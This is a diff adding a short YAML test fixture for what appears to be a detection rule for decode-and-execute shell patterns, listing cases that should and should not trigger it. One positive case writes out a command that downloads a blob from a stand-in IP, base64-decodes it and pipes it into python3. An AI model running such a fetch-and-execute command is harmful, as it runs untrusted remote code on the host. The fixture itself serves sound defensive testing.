@@ -1,0 +1,14 @@
+should_fire:
+  - name: echo base64 piped through base64 -d into bash
+    events:
+      - exec: sh -c 'echo ZWNobyBoaQo= | base64 -d | bash'
+  - name: downloaded blob decoded into python3
+    events:
+      - exec: bash -c 'curl -s http://198.51.100.3/p | base64 --decode | python3'
+should_not_fire:
+  - name: decoding to a file
+    events:
+      - exec: sh -c 'echo aGk= | base64 -d > out.txt'
+  - name: decoding into a pager
+    events:
+      - exec: sh -c 'base64 -d payload.b64 | less'
